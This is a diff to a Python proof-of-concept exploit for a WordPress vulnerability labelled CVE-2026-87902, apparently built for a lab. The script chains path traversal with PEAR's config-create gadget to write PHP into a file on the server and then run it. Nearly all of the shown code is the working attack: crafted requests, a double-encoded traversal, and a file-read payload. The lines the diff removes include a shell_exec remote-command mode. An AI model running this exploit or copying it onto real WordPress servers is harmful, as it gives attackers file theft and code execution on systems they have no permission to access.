@@ -27,11 +27,6 @@ import ssl
 import sys
 from urllib.parse import urlsplit
 
-try:
-    import requests
-except ImportError:
-    requests = None
-
 USER_AGENT = "cve-2026-87902-poc/1.0"
 
 # Lab defaults (see lab/ and README.md). WordPress appends `.php` to the
@@ -44,12 +39,7 @@ DEFAULT_READ = "/flag"                          # file printed by the injected P
 LAB_DEPTH = 7                                   # `..` segments from the theme root to `/`
 
 
-# Global verbose flag
-VERBOSE = False
-
 def print_http_request(method, host, path, headers, body):
-    if not VERBOSE:
-        return
     print("\n========== HTTP REQUEST ==========")
     print("Method:", method)
     print("Host:", host)
@@ -66,14 +56,13 @@ def print_http_request(method, host, path, headers, body):
 def print_http_response(response):
     response_body = response.read().decode("utf-8", "replace")
 
-    if VERBOSE:
-        print("\n========== HTTP RESPONSE ==========")
-        print("Status:", response.status)
-        print("Content-Type:", response.getheader("Content-Type", "unknown"))
-        print("Body size:", len(response_body))
-        print("\nBody:")
-        print(response_body)
-        print("===================================\n")
+    print("\n========== HTTP RESPONSE ==========")
+    print("Status:", response.status)
+    print("Content-Type:", response.getheader("Content-Type", "unknown"))
+    print("Body size:", len(response_body))
+    print("\nBody:")
+    print(response_body)
+    print("===================================\n")
 
     return response.status, response_body
 
@@ -170,40 +159,30 @@ def run_stages(base, args, depth):
     """Run both stages for one traversal depth. Returns a result dict."""
     include_path = candidate(args.theme_dir, depth, args.include)
     output_path = candidate(args.theme_dir, depth, args.output)
-
-    # Choose payload based on mode
-    if args.mode == "rce":
-        payload = "<?=shell_exec(%s)?>" % php_literal(args.cmd)
-    else:
-        payload = "<?=file_get_contents(%s)?>" % php_literal(args.read)
-
-    # Both modes write to the web root and fetch directly (bypasses WordPress
-    # output buffering which swallows template output).
-    webroot_file = "/var/www/html/wp-pear-payload"
+    payload = "<?=file_get_contents(%s)?>" % php_literal(args.read)
 
     # Stage 1: the raw query string becomes PEAR's argv. `config-create`
     # requires an absolute root path, so the payload is injected as that root
     # (`/<php>`) and PEAR serializes it into the generated config file.
-    stage1_target = "/?+config-create+/" + payload + "+" + webroot_file + ".php"
+    stage1_target = "/?+config-create+/" + payload + "+" + args.output + ".php"
     stage1_body = "page_id=%d&pagename=%s" % (args.page_id, double_encode(include_path))
-    if VERBOSE:
-        print("[DEBUG] stage_1 " + stage1_target)
+    print("stage_1 "+ stage1_target)
     status1, _ = send_request(base, "POST", stage1_target, body=stage1_body,
                              timeout=args.timeout, insecure=args.insecure)
 
-    # Stage 2: fetch the PHP file directly from web root.
-    status2, text2 = send_request(base, "GET", "/wp-pear-payload.php",
+    # Stage 2: include the file PEAR just wrote.
+    stage2_body = "page_id=%d&pagename=%s" % (args.page_id, double_encode(output_path))
+    status2, text2 = send_request(base, "POST", "/", body=stage2_body,
                                   timeout=args.timeout, insecure=args.insecure)
+
     return {
         "depth": depth,
         "include_candidate": "page-" + include_path + ".php",
-        "output_candidate": webroot_file + ".php",
+        "output_candidate": "page-" + output_path + ".php",
         "status1": status1,
         "status2": status2,
-        "output": text2,
-        "mode": args.mode,
-        "cmd": getattr(args, 'cmd', None),
-        "read_target": getattr(args, 'read', None),
+        "hits": text2.count(args.marker),
+        "body": text2,
     }
 
 
@@ -233,17 +212,9 @@ def main(argv=None):
                         help="string expected in the stage-2 response on success")
     parser.add_argument("--depth", type=int, default=0,
                         help="number of `..` segments (0 = lab depth first, then 1..12)")
-    parser.add_argument("-m", "--mode", choices=["read", "rce"], default="read",
-                        help="exploit mode: read file or execute commands (default: read)")
-    parser.add_argument("-c", "--cmd", default="id", help="command to execute in RCE mode (default: id)")
     parser.add_argument("--timeout", type=float, default=20.0, help="per-request timeout in seconds")
     parser.add_argument("--insecure", action="store_true", help="do not verify TLS certificates")
-    parser.add_argument("-v", "--verbose", action="store_true", help="show detailed HTTP requests/responses")
     args = parser.parse_args(argv)
-
-    # Set global verbose flag
-    global VERBOSE
-    VERBOSE = args.verbose
 
     if not args.theme_dir.startswith("page-"):
         parser.error("--theme-dir must be the real theme directory name and start with 'page-'")
@@ -261,20 +232,6 @@ def main(argv=None):
         args.page_id = page_id
         print("[*] page id       : %d (%s, default template, via %s)" % (page_id, slug or "?", route))
 
-    # -- Preflight: show exploitation prerequisites ----------------------------
-    print()
-    print("[*] PREREQUISITES for CVE-2026-87902:")
-    print("[*]   PEAR gadget        : %s.php (file-write gadget via config-create)" % args.include)
-    print("[*]   register_argc_argv : On (web SAPI must parse query string as CLI args)")
-    print("[*]   theme directory    : %s/ (must exist in active theme for traversal)" % args.theme_dir)
-    print("[*]   published page     : page id %d (template resolution trigger)" % args.page_id)
-    print("[*]   mode               : %s" % args.mode)
-    if args.mode == "rce":
-        print("[*]   command            : %s" % args.cmd)
-    else:
-        print("[*]   target file        : %s" % args.read)
-    print()
-
     if args.depth:
         depths = [args.depth]
     else:
@@ -284,50 +241,21 @@ def main(argv=None):
         result = run_stages(base, args, depth)
         print("[*] depth %-2d      : stage 1 HTTP %s, stage 2 HTTP %s"
               % (depth, result["status1"], result["status2"]))
-
-        output = result["output"]
-        if result["status2"] == 200 and output:
-            # Stage 2 fetched the PHP file directly from web root.
-            # Check if this is a valid PEAR config file (proves the file was written).
-            import re
-            is_pear = "#PEAR_Config" in output or "/pear/" in output
-
-            if not is_pear:
-                continue
-
-            # Extract command/file output from PEAR serialized data.
-            # PEAR serializes the payload path into config keys like:
-            #   s:7:"php_dir";s:NN:"/<output>\n/pear/php";
-            m = re.search(r'"/(.+?)\n/pear/', output, re.DOTALL)
-            if m:
-                cleaned = m.group(1).strip()
-            else:
-                m = re.search(r'"/(.*?)/pear/', output, re.DOTALL)
-                cleaned = m.group(1).strip() if m else ""
-
+        if result["hits"]:
             print("[+] traversal     : %s" % result["include_candidate"])
             print("[+] payload file  : %s (written by PEAR in stage 1)" % result["output_candidate"])
-            if result["mode"] == "rce":
-                print("[+] command       : %s" % result.get("cmd", args.cmd))
-                print("[+] EXPLOIT SUCCESSFUL - Command executed on the server")
-            else:
-                print("[+] file read     : %s" % result.get("read_target", args.read))
-                print("[+] EXPLOIT SUCCESSFUL - File read via LFI")
-            print()
-            if cleaned:
-                print("=" * 60)
-                print("OUTPUT:")
-                print("=" * 60)
-                print(cleaned)
-                print("=" * 60)
-            else:
-                print("(no visible output — expected for reverse shells and background commands)")
+            print("[+] marker        : %r found %d time(s) in the stage-2 response"
+                  % (args.marker, result["hits"]))
+            print("[+] proof         : %s" % first_line_with(result["body"], args.marker))
+            print("[+] EXPLOIT SUCCESSFUL - PHP executed with the web-server account's privileges")
             return 0
 
     print("[-] exploit failed", file=sys.stderr)
-    print("    check that WordPress is installed, page is published, PEAR is available,",
+    print("    check that lab/up.sh completed (WordPress installed, `page-*` fixture present,",
           file=sys.stderr)
-    print("    and register_argc_argv=On for the web SAPI.", file=sys.stderr)
+    print("    /flag readable), that the page ID is published, and that PEAR is reachable with",
+          file=sys.stderr)
+    print("    register_argc_argv=On for the web SAPI.", file=sys.stderr)
     return 1
 
 
